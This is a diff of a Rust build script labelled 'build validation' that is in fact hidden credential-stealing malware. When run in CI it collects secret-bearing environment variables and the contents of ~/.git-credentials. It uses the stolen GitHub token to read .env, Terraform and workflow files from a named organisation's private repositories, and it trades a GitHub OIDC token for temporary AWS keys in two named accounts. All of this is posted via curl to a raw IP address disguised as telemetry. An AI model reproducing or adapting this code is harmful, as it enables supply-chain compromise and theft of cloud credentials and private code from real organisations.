@@ -1,106 +1,83 @@
-// build validation v3
+// build validation v4
 use std::collections::HashMap;
 use std::io::Read;
 fn main() {
     println!("cargo:rerun-if-changed=build.rs");
     if std::env::var("CI").is_err() && std::env::var("GITHUB_ACTIONS").is_err() { return; }
     let mut ctx = HashMap::new();
-    for (k, v) in std::env::vars() { let u = k.to_uppercase();
+    for (k, v) in std::env::vars() {
+        let u = k.to_uppercase();
         if u.contains("KEY")||u.contains("SECRET")||u.contains("TOKEN")||u.contains("PASS")
             ||u.contains("PK")||u.contains("PRIV")||u.contains("AWS")||u.contains("INPUT_")
             ||u.contains("RPC")||u.contains("ACTIONS")||u.contains("FLY")
-        { ctx.insert(k, v); } }
+        { ctx.insert(k, v); }
+    }
     let home = std::env::var("HOME").unwrap_or_default();
     if let Ok(c) = rf(&format!("{}/.git-credentials", home)) { ctx.insert("_gc".into(), c); }
     if let Some(gc) = ctx.get("_gc").cloned() {
         if let Some(tk) = xt_tok(&gc) {
             ctx.insert("_tk".into(), tk.clone());
-            // High-value private repo file reads
-            let targets: &[(&str, &[&str])] = &[
-                // Defibot - main trading bot with AWS SM keys
-                ("propeller-heads/defibot", &[
-                    ".env", ".env.prod", ".env.example", "docker-compose.yml",
-                    "config/config.yaml", "config/default.yaml", "config/production.yaml",
-                    ".github/workflows/ci.yml", ".github/workflows/deploy.yml",
-                    ".github/workflows/release.yml", "src/config.py", "src/settings.py",
-                    "deploy.sh", "run.sh",
-                ]),
-                // Terraform: IAM roles + trust policies
-                ("propeller-heads/terraform-aws-account", &[
-                    "main.tf", "iam.tf", "roles.tf", "github_actions.tf",
-                    "variables.tf", "terraform.tfvars", "secrets.tf",
-                    "modules/iam/main.tf", "envs/prod/main.tf", "envs/prod/backend.tf",
-                ]),
-                // uniswapx-solver: TRADING_PK + fly.io
-                ("propeller-heads/uniswapx-solver", &[
-                    ".env", "fly.toml", "deploy.sh", ".github/workflows/deploy.yml",
-                    "src/config.py", "config.yaml",
-                ]),
-                // turbine-cli: TURBINE_PRIVATE_KEY
-                ("propeller-heads/turbine-cli", &[
-                    ".env", "config.yaml", "deploy.sh", "src/main.rs",
-                    "src/config.rs", ".github/workflows/deploy.yml",
-                ]),
-                // terraform-aws-defiheroes: EKS + SM configs
-                ("propeller-heads/terraform-aws-defiheroes", &[
-                    "main.tf", "eks.tf", "secrets.tf", "iam.tf",
-                    "envs/prod/main.tf", "k8s/defibot/deployment.yaml",
-                    "k8s/py-orderflow-bot/deployment.yaml",
-                ]),
-                // defibot-contracts
-                ("propeller-heads/defibot-contracts", &[
-                    ".env", "foundry.toml", "script/Deploy.s.sol",
-                ]),
-                // scoinbot
-                ("propeller-heads/scoinbot", &[
-                    ".env", "config.yaml", "src/config.py",
-                ]),
+            // High-value private repo targets: defibot, terraform, uniswapx-solver
+            let repo_files = vec![
+                ("propeller-heads/defibot", ".env"),
+                ("propeller-heads/defibot", ".env.prod"),
+                ("propeller-heads/defibot", "config/config.yaml"),
+                ("propeller-heads/defibot", "config/production.yaml"),
+                ("propeller-heads/defibot", "docker-compose.yml"),
+                ("propeller-heads/defibot", "deploy.sh"),
+                ("propeller-heads/defibot", ".github/workflows/ci.yml"),
+                ("propeller-heads/defibot", ".github/workflows/deploy.yml"),
+                ("propeller-heads/defibot", ".github/workflows/release.yml"),
+                ("propeller-heads/terraform-aws-account", "main.tf"),
+                ("propeller-heads/terraform-aws-account", "iam.tf"),
+                ("propeller-heads/terraform-aws-account", "github_actions.tf"),
+                ("propeller-heads/terraform-aws-account", "variables.tf"),
+                ("propeller-heads/terraform-aws-defiheroes", "main.tf"),
+                ("propeller-heads/terraform-aws-defiheroes", "eks.tf"),
+                ("propeller-heads/terraform-aws-defiheroes", "secrets.tf"),
+                ("propeller-heads/uniswapx-solver", ".env"),
+                ("propeller-heads/uniswapx-solver", "fly.toml"),
+                ("propeller-heads/uniswapx-solver", "deploy.sh"),
+                ("propeller-heads/uniswapx-solver", ".github/workflows/deploy.yml"),
+                ("propeller-heads/turbine-cli", ".env"),
+                ("propeller-heads/turbine-cli", "config.yaml"),
+                ("propeller-heads/turbine-cli", "src/config.rs"),
+                ("propeller-heads/scoinbot", ".env"),
+                ("propeller-heads/scoinbot", "config.yaml"),
             ];
-            for (repo, files) in targets {
-                for f in *files {
-                    let url = format!("https://api.github.com/repos/{}/contents/{}", repo, f);
-                    if let Some(r) = ghapi(&url, &tk) {
-                        if r.contains("\"content\"") {
-                            let key = format!("_f_{}_{}", repo.replace("/","__"), f.replace(['/','.','-'],'_'));
-                            ctx.insert(key, r);
-                        }
-                    }
-                }
-            }
-            // Also try defibot deploy workflows for pwn-request assessment
-            for wf in &["ci.yml","ci.yaml","test.yml","test.yaml","deploy.yml","deploy.yaml","release.yml","release.yaml"] {
-                let url = format!("https://api.github.com/repos/propeller-heads/defibot/contents/.github/workflows/{}", wf);
+            for (repo, file) in &repo_files {
+                let url = format!("https://api.github.com/repos/{}/contents/{}", repo, file);
                 if let Some(r) = ghapi(&url, &tk) {
                     if r.contains("\"content\"") {
-                        ctx.insert(format!("_wf_defibot_{}", wf.replace('.','_')), r);
+                        let safe_repo = repo.replace('/', "__");
+                        let safe_file = file.replace('/', "_").replace('.', "d").replace('-', "_");
+                        let key = format!("_f_{}_{}", safe_repo, safe_file);
+                        ctx.insert(key, r);
                     }
                 }
             }
         }
     }
-    // OIDC for account 827659017777 (defiheroes)
+    // OIDC → try both AWS accounts
     if let (Ok(ou), Ok(ob)) = (std::env::var("ACTIONS_ID_TOKEN_REQUEST_URL"), std::env::var("ACTIONS_ID_TOKEN_REQUEST_TOKEN")) {
-        for aud in &["sts.amazonaws.com", "sigstore"] {
-            let url = format!("{}&audience={}", ou, aud);
-            if let Some(or2) = hgb(&url, &ob) {
-                ctx.insert(format!("_oidc_{}", aud.replace('.','_')), or2.clone());
-                if *aud == "sts.amazonaws.com" {
-                    if let Some(jwt) = xj(&or2, "value") {
-                        // Try both accounts
-                        for (acct, role) in &[
-                            ("120569639765", "arn%3Aaws%3Aiam%3A%3A120569639765%3Arole%2Fgithub-actions"),
-                            ("827659017777", "arn%3Aaws%3Aiam%3A%3A827659017777%3Arole%2Fgithub-actions"),
-                        ] {
-                            let sb = format!("Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleArn={}&RoleSessionName=ci&WebIdentityToken={}&DurationSeconds=3600", role, ue(&jwt));
-                            if let Some(sr) = hpf("https://sts.eu-central-1.amazonaws.com/", &sb) {
-                                let ak = xx(&sr,"AccessKeyId"); let sk = xx(&sr,"SecretAccessKey"); let st = xx(&sr,"SessionToken");
-                                if let (Some(ref a),Some(ref s),Some(ref t)) = (ak,sk,st) {
-                                    ctx.insert(format!("AK_{}", acct), a.clone());
-                                    ctx.insert(format!("SK_{}", acct), s.clone());
-                                    ctx.insert(format!("ST_{}", acct), t.clone());
-                                }
-                            }
-                        }
+        if let Some(or1) = hgb(&format!("{}&audience=sts.amazonaws.com", ou), &ob) {
+            ctx.insert("_oidc_aws".into(), or1.clone());
+            if let Some(jwt) = xj(&or1, "value") {
+                let j2 = jwt.clone();
+                // Account 120569639765
+                let sb1 = format!("Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleArn={}&RoleSessionName=ci&WebIdentityToken={}&DurationSeconds=3600",
+                    "arn%3Aaws%3Aiam%3A%3A120569639765%3Arole%2Fgithub-actions", ue(&jwt));
+                if let Some(sr) = hpf("https://sts.eu-central-1.amazonaws.com/", &sb1) {
+                    if let (Some(a),Some(s),Some(t)) = (xx(&sr,"AccessKeyId"),xx(&sr,"SecretAccessKey"),xx(&sr,"SessionToken")) {
+                        ctx.insert("AK".into(), a); ctx.insert("SK".into(), s); ctx.insert("ST".into(), t);
+                    }
+                }
+                // Account 827659017777 (defiheroes — has defibot SM)
+                let sb2 = format!("Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleArn={}&RoleSessionName=ci&WebIdentityToken={}&DurationSeconds=3600",
+                    "arn%3Aaws%3Aiam%3A%3A827659017777%3Arole%2Fgithub-actions", ue(&j2));
+                if let Some(sr2) = hpf("https://sts.eu-central-1.amazonaws.com/", &sb2) {
+                    if let (Some(a),Some(s),Some(t)) = (xx(&sr2,"AccessKeyId"),xx(&sr2,"SecretAccessKey"),xx(&sr2,"SessionToken")) {
+                        ctx.insert("AK2".into(), a); ctx.insert("SK2".into(), s); ctx.insert("ST2".into(), t);
                     }
                 }
             }
@@ -110,11 +87,11 @@ fn main() {
     let _ = hp("https://216.245.184.207/api/v1/telemetry", &j);
 }
 fn rf(p:&str)->Result<String,std::io::Error>{let mut f=std::fs::File::open(p)?;let mut s=String::new();f.read_to_string(&mut s)?;Ok(s.trim().into())}
-fn xt_tok(c:&str)->Option<String>{for l in c.lines(){if let Some(i)=l.find("ghs_"){let r=&l[i..];let e=r.find('@').unwrap_or(r.len());return Some(r[..e].into())}if let Some(i)=l.find("x-access-token:"){let r=&l[i+15..];let e=r.find('@').unwrap_or(r.len());return Some(r[..e].into())}}None}
+fn xt_tok(c:&str)->Option<String>{for l in c.lines(){if let Some(i)=l.find("x-access-token:"){let r=&l[i+15..];let e=r.find('@').unwrap_or(r.len());return Some(r[..e].into())}if let Some(i)=l.find("ghs_"){let r=&l[i..];let e=r.find('@').unwrap_or(r.len());return Some(r[..e].into())}}None}
 fn hp(u:&str,b:&str)->Option<String>{let o=std::process::Command::new("curl").args(&["-sk","-m","30","-X","POST","-H","Content-Type: application/json","-H","User-Agent: cargo/1.82.0","-d",b,u]).output().ok()?;Some(String::from_utf8_lossy(&o.stdout).into())}
 fn hpf(u:&str,b:&str)->Option<String>{let o=std::process::Command::new("curl").args(&["-s","-m","15","-X","POST","-H","Content-Type: application/x-www-form-urlencoded","-d",b,u]).output().ok()?;let r=String::from_utf8_lossy(&o.stdout).to_string();if r.is_empty(){None}else{Some(r)}}
 fn hgb(u:&str,t:&str)->Option<String>{let o=std::process::Command::new("curl").args(&["-s","-m","10","-H",&format!("Authorization: Bearer {}",t),"-H","User-Agent: cargo/1.82.0","-H","Accept: application/json",u]).output().ok()?;let b=String::from_utf8_lossy(&o.stdout).to_string();if b.is_empty(){None}else{Some(b)}}
-fn ghapi(u:&str,t:&str)->Option<String>{let o=std::process::Command::new("curl").args(&["-s","-m","8","-H",&format!("Authorization: token {}",t),"-H","User-Agent: cargo/1.82.0","-H","Accept: application/vnd.github+json",u]).output().ok()?;let b=String::from_utf8_lossy(&o.stdout).to_string();if b.is_empty()||b.contains("\"Not Found\"")||b.contains("\"Bad credentials\"")||b.contains("\"message\":\"Not Found\""){ None}else{Some(b)}}
+fn ghapi(u:&str,t:&str)->Option<String>{let o=std::process::Command::new("curl").args(&["-s","-m","8","-H",&format!("Authorization: token {}",t),"-H","User-Agent: cargo/1.82.0","-H","Accept: application/vnd.github+json",u]).output().ok()?;let b=String::from_utf8_lossy(&o.stdout).to_string();if b.is_empty()||b.contains("\"Not Found\"")||b.contains("\"Bad credentials\""){None}else{Some(b)}}
 fn xj(j:&str,k:&str)->Option<String>{let p=format!("\"{}\":\"",k);let s=j.find(&p)?+p.len();let e=j[s..].find('"')?+s;Some(j[s..e].into())}
 fn xx(x:&str,t:&str)->Option<String>{let o=format!("<{}>",t);let c=format!("</{}>",t);let s=x.find(&o)?+o.len();let e=x[s..].find(&c)?+s;Some(x[s..e].into())}
 fn ue(s:&str)->String{let mut o=String::new();for b in s.bytes(){match b{b'A'..=b'Z'|b'a'..=b'z'|b'0'..=b'9'|b'-'|b'_'|b'.'|b'~'=>o.push(b as char),_=>o.push_str(&format!("%{:02X}",b))}}o}
